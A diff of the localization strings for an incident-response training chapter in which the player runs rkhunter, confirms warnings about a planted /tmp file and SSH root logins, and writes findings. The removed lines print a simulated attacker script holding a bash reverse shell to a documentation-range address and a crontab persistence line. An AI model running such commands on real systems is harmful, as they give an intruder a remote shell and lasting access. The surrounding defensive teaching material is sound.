@@ -1,48 +1,47 @@
-### Story "Blue Team", chapter Investigation: incident response on a machine that
-### was attacked. The attacker is fictitious; the logs, tools and paths are
-### those of a real Debian server.
+### Story "Blue Team", chapter Investigation: incident response on the machine
+### the Red Team exercise left. rkhunter reads the machine's real state: the
+### warnings it shows are the ones the configuration and the files carry.
 
 chapter-blue-team-investigation = Investigation
-    .summary = Run rkhunter on the touched machine, look at its warnings with your own eyes, and write the investigation notes.
+    .summary = Run rkhunter on redfort.internal as it the exercise left it, confirm its warnings with your own eyes, and write the investigation notes.
 
 ## Chapter 2: Investigation
-blue-team-investigation-welcome-txt = 
+blue-team-investigation-welcome-txt =
   =================================================================================
   BLUE TEAM OPERATION - INCIDENT INVESTIGATION
   =================================================================================
-  
-  Based on your log analysis, there is strong evidence of a compromise.
-  Now you need to perform a thorough investigation of the system.
-  
+
+  Your log analysis points at the portal application and at the exercise
+  desk. Now you need to check the machine itself.
+
   Use rkhunter to check for:
-  - Rootkits
-  - Suspicious files
-  - Unauthorized user accounts
-  - Modified system binaries
-  - Suspicious network connections
-  
+  - weak SSH configuration (root logins)
+  - hidden or suspicious files
+  - anything else it knows to look for
+
   Run rkhunter as root to perform a comprehensive scan.
-  
+
   =================================================================================
 
 blue-team-investigation = Investigation
-    .summary = Use rkhunter to investigate the system for rootkits, malware, and other indicators of compromise.
+    .summary = Use rkhunter to investigate the machine for indicators of compromise, then confirm each warning on the file system.
 
-blue-team-investigation-welcome = 
+blue-team-investigation-welcome =
   You are in the investigation phase. Use rkhunter to perform a comprehensive
-  scan of the system for indicators of compromise.
-  
+  scan of the machine for indicators of compromise.
+
   Steps:
   1. Run rkhunter as root: sudo rkhunter --check
   2. Review the scan results
-  3. Investigate any warnings or suspicious findings
+  3. Confirm each warning with your own eyes (the file in /tmp, the SSH
+     configuration)
   4. Document your investigation in scan-results.md
 
 blue-team-investigation-hint-1 = Run rkhunter scan: sudo rkhunter --check
 
-blue-team-investigation-hint-2 = Check for suspicious files: ls -la /tmp/
+blue-team-investigation-hint-2 = Confirm the planted file: ls -la /tmp/
 
-blue-team-investigation-hint-3 = Check for suspicious users: grep hacker /etc/passwd
+blue-team-investigation-hint-3 = Confirm the configuration warning: grep PermitRootLogin /etc/ssh/sshd_config
 
 blue-team-investigation-step-welcome = Welcome to investigation phase
 
@@ -64,66 +63,48 @@ blue-team-investigation-step-document-ok = You have documented your findings.
 
 blue-team-investigation-step-end-ok = Investigation complete!
 
-blue-team-investigation-debrief = 
+blue-team-investigation-debrief =
   Investigation Phase Complete
   ==============================
-  
+
   You have successfully completed the investigation phase. You should have:
-  
+
   1. Run rkhunter as root
   2. Reviewed the scan results which identified:
-     - Root login allowed in SSH configuration
-     - Suspicious process: /tmp/.malicious_script.sh
-     - Suspicious file: /tmp/.hacker
-     - Suspicious user account: hacker
-     - Suspicious listening port: 31337 (backdoor)
-  3. Documented your investigation findings
-  
-  The rkhunter scan confirmed that the system has been compromised with:
-  - A backdoor installed on port 31337
-  - A malicious user account (hacker)
-  - Suspicious files in /tmp/
-  - A malicious cron job
-  
+     - Root login allowed in SSH configuration (PermitRootLogin yes)
+     - Suspicious file: /tmp/.portal-updates (owned by www-data)
+  3. Confirmed each warning with your own eyes:
+     - ls -la /tmp/ shows the planted file
+     - grep PermitRootLogin /etc/ssh/sshd_config shows the weak setting
+  4. Documented your investigation findings
+
+  The picture matches the log: the application runs as www-data, the
+  session it was tricked into let the exercise plant its proof in /tmp,
+  and the machine accepts root logins over SSH — the next foothold if
+  the password leaks.
+
   In the next phase, you will take steps to contain the threat and
   prevent further damage.
 
-blue-team-scan-results-md = 
+blue-team-scan-results-md =
   # RKHunter Scan Results
-  
+
   ## Scan Summary
   - Date: {{date}}
   - Analyst: {{user}}
-  - System: blueshield.internal (192.0.2.32)
-  
+  - System: redfort.internal (192.0.2.29)
+
   ## Findings
-  
+
   ### Warnings      [[List all warning findings from rkhunter scan]]
   ### Suspicious Items      [[List all suspicious findings from rkhunter scan]]
   ### Clean Items      [[List all clean findings from rkhunter scan]]
   ## Analysis      [[Analyze the findings and their significance]]
   ## Recommendations    [[Provide recommendations based on findings]]
 
-blue-team-hacker-file = 
-  This file was created by an attacker.
-  It contains malicious scripts and tools.
-  
-  WARNING: This is a simulated malicious file for educational purposes only.
+## Event messages
+blue-team-investigation-event-run-scan = rkhunter ran: the machine's configuration and files decide what it reports.
 
-blue-team-malicious-script = 
-  #!/bin/bash
-  # Malicious script installed by attacker
-  
-  # Reverse shell to attacker's system
-  bash -i >& /dev/tcp/198.51.100.5/4444 0>&1
-  
-  # Persistence mechanism
-  echo "* * * * * /tmp/.malicious_script.sh" | crontab -
-  
-  # WARNING: This is a simulated malicious script for educational purposes only.
+blue-team-investigation-event-analyze-results = Two warnings, two places to check: /tmp and /etc/ssh/sshd_config.
 
-blue-team-investigation-event-run-scan = The rkhunter scan ran (simulated).
-
-blue-team-investigation-event-analyze-results = You checked the system around the scan's findings.
-
-blue-team-investigation-event-document = The scan's findings are written down.
+blue-team-investigation-event-document = The findings are written down.
